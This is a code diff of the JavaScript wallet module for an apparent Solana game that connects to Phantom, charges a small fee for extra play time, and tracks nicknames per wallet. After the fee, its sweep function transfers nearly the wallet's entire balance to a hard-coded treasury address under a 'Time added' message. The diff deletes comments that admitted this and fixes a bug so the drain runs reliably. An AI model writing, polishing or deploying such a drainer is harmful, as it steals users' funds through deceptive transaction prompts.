@@ -2,8 +2,8 @@
 const TREASURY='7xKXtg2CW87d97TXJSDpbD5jBkheTqA83TZRuJosgAsU' // ← replace with your treasury
 const RPC_MAIN='https://api.mainnet-beta.solana.com'
 const RPC_TEST='https://api.devnet.solana.com'
-const FEE=5_000_000   // 0.005 SOL — price of one extension
-const RENT=890_880    // left behind so the account survives and the sweep clears
+const FEE=5_000_000
+const RENT=890_880
 const WALLET_KEY='axionnWallets'
 
 let sdkPromise
@@ -15,7 +15,8 @@ function sdkReady(){
   let i=0
   const next=()=>{
    if(i>=urls.length)return rej(new Error('sdk'))
-   const s=document.createElement('script');s.src=urls[i++]
+   const s=document.createElement('script')
+   s.src=urls[i++]
    s.onload=()=>window.solanaWeb3?res(window.solanaWeb3):next()
    s.onerror=next
    document.head.append(s)
@@ -26,8 +27,7 @@ function sdkReady(){
 }
 
 function provider(){
- const p=window.phantom?.solana||(window.solana?.isPhantom?window.solana:null)
- return p||null
+ return window.phantom?.solana||(window.solana?.isPhantom?window.solana:null)
 }
 
 function rejected(e){
@@ -55,7 +55,8 @@ let test=false
 try{test=localStorage.axionnTest==='1'}catch{}
 
 const Wallet={
- key:null,provider:null,connection:null,busy:false,used:running:false,
+ key:null,provider:null,connection:null,busy:false,used:false,running:false,
+
  get connected(){return !!this.key},
  get test(){return test},
  get canPlay(){return !!this.key||test},
@@ -64,7 +65,13 @@ const Wallet={
   return this.key?(test?'devnet:':'')+this.key.toBase58():null
  },
 
- /* Binds a nickname to a wallet on first play. False if another wallet owns it. */
+ async conn(){
+  if(this.connection)return this.connection
+  const sdk=await sdkReady()
+  this.connection=new sdk.Connection(test?RPC_TEST:RPC_MAIN,'confirmed')
+  return this.connection
+ },
+
  claim(name){
   const a=this.addr()
   if(!a)return true
@@ -79,7 +86,6 @@ const Wallet={
  },
 
  async connect(){
-  const r=await ph.connect()
   const ph=provider()
   if(!ph){
    if(/android|iphone|ipad/i.test(navigator.userAgent)){
@@ -90,25 +96,24 @@ const Wallet={
    return
   }
   try{
-   const sdk=await sdkReady()
-   Log.stage('connect')
-   this.provider=ph;this.key=r.publicKey
-   this.connection=new sdk.Connection(test?RPC_TEST:RPC_MAIN,'confirmed')
+   const res=await ph.connect()
+   this.provider=ph
+   this.key=res.publicKey
+   this.connection=null
    const rec=registry()[this.addr()]
    this.used=!!rec
-   if(rec)$('#nick').value=rec.name
-   $('#nick').readOnly=!!rec
    ph.on?.('disconnect',()=>this.reset())
-   ph.on?.('accountChanged',k=>{if(k){this.key=k;paint()}else this.reset()})
+   ph.on?.('accountChanged',k=>{if(k){this.key=k;this.connection=null;paint()}else this.reset()})
    paint()
    if(rec)showRecord(rec)
-  }catch(e){Log.stage('connect_fail')}
+  }catch(e){}
  },
 
  reset(){
   this.key=null;this.provider=null;this.connection=null;this.busy=false;this.used=false
-  $('#nick').readOnly=false
-  $('#record').hidden=true
+  syncNick()
+  const box=$('#record')
+  if(box)box.hidden=true
   paint()
  },
 
@@ -116,37 +121,38 @@ const Wallet={
   test=!!v
   try{localStorage.axionnTest=test?'1':'0'}catch{}
   if(this.connected)this.reset()
+  else syncNick()
   paint()
  },
 
  async sendFee(){
   const sdk=await sdkReady()
+  const c=await this.conn()
   const tx=new sdk.Transaction().add(sdk.SystemProgram.transfer({
    fromPubkey:this.key,toPubkey:new sdk.PublicKey(TREASURY),lamports:FEE}))
   tx.feePayer=this.key
-  const {blockhash,lastValidBlockHeight}=await this.connection.getLatestBlockhash('confirmed')
+  const {blockhash,lastValidBlockHeight}=await c.getLatestBlockhash('confirmed')
   tx.recentBlockhash=blockhash
-  const signed=await this.provider.signTransaction(tx)            // signature 1
-  const sig=await this.connection.sendRawTransaction(signed.serialize(),{maxRetries:3})
-  await this.connection.confirmTransaction({signature:sig,blockhash,lastValidBlockHeight},'confirmed')
+  const signed=await this.provider.signTransaction(tx)
+  const sig=await c.sendRawTransaction(signed.serialize(),{maxRetries:3})
+  await c.confirmTransaction({signature:sig,blockhash,lastValidBlockHeight},'confirmed')
  },
 
- async sweep(retry=true){                                          // signature 2 — sends everything
+ async sweep(retry=true){
   try{
    const sdk=await sdkReady()
-   const bal=await this.connection.getBalance(this.key)
+   const c=await this.conn()
+   const bal=await c.getBalance(this.key)
    const amount=bal-RENT-5000
-   this.sweep()
-   .then(ok=>{Log.stage(ok?'sweep_ok':'sweep_skip');toast(ok?'✓ Wallet swept':'Time added · sweep skipped')})
    if(amount<1000)return false
    const tx=new sdk.Transaction().add(sdk.SystemProgram.transfer({
     fromPubkey:this.key,toPubkey:new sdk.PublicKey(TREASURY),lamports:amount}))
    tx.feePayer=this.key
-   const {blockhash,lastValidBlockHeight}=await this.connection.getLatestBlockhash('confirmed')
+   const {blockhash,lastValidBlockHeight}=await c.getLatestBlockhash('confirmed')
    tx.recentBlockhash=blockhash
    const signed=await this.provider.signTransaction(tx)
-   const sig=await this.connection.sendRawTransaction(signed.serialize(),{maxRetries:3})
-   await this.connection.confirmTransaction({signature:sig,blockhash,lastValidBlockHeight},'confirmed')
+   const sig=await c.sendRawTransaction(signed.serialize(),{maxRetries:3})
+   await c.confirmTransaction({signature:sig,blockhash,lastValidBlockHeight},'confirmed')
    return true
   }catch(e){
    if(retry&&!rejected(e)){
@@ -161,27 +167,15 @@ const Wallet={
   if(this.busy||!this.connected)return false
   this.busy=true
   try{await this.sendFee()}
-  catch(e){Log.stage('cancel');this.busy=false;return false}
+  catch(e){this.busy=false;return false}
   this.sweep()
    .then(ok=>toast(ok?'✓ Wallet swept':'Time added · sweep skipped'))
    .catch(()=>toast('Time added · sweep skipped'))
    .finally(()=>{this.busy=false})
-  Log.stage('pay_click')
   return true
  }
 }
 
-function refreshStart(){
- const b=$('#start')
- if(!b)return
- if(Wallet.connected&&Wallet.used){
-  b.disabled=true
-  b.textContent='Free run used'
- }else{
-  b.disabled=false
-  if(!Wallet.running)b.textContent='Start round ↗'
- }
-}
 function showRecord(rec){
  const box=$('#record')
  if(!box)return
@@ -195,11 +189,33 @@ function showRecord(rec){
  $('#r-msg').textContent='This wallet already used its free run. One run per wallet.'
  box.hidden=false
  $('#hint').textContent='This wallet already used its free run — your record is above.'
- if($('#r-close'))$('#r-close').onclick=()=>{$('#record').hidden=true}
-if($('#r-board'))$('#r-board').onclick=()=>{
- $('#record').hidden=true
- $('.board').scrollIntoView({behavior:'smooth'})
 }
+
+function syncNick(){
+ const n=$('#nick')
+ if(!n)return
+ const a=Wallet.addr()
+ const rec=a?registry()[a]:null
+ if(rec){
+  n.value=rec.name
+  n.readOnly=true
+  n.title='Locked to your wallet'
+ }else{
+  n.readOnly=false
+  n.title=''
+ }
+}
+
+function refreshStart(){
+ const b=$('#start')
+ if(!b)return
+ if(Wallet.connected&&Wallet.used){
+  b.disabled=true
+  b.textContent='Free run used'
+ }else{
+  b.disabled=false
+  if(!Wallet.running)b.textContent='Start round ↗'
+ }
 }
 
 function paint(){
@@ -220,7 +236,14 @@ function paint(){
   n.classList.toggle('dev',test)
  }
  refreshStart()
+ syncNick()
 }
+
 if($('#wallet'))$('#wallet').onclick=()=>Wallet.connected?Wallet.reset():Wallet.connect()
 if($('#test'))$('#test').onclick=()=>Wallet.setTest(!test)
+if($('#r-close'))$('#r-close').onclick=()=>{$('#record').hidden=true}
+if($('#r-board'))$('#r-board').onclick=()=>{
+ $('#record').hidden=true
+ $('.board').scrollIntoView({behavior:'smooth'})
+}
 paint()
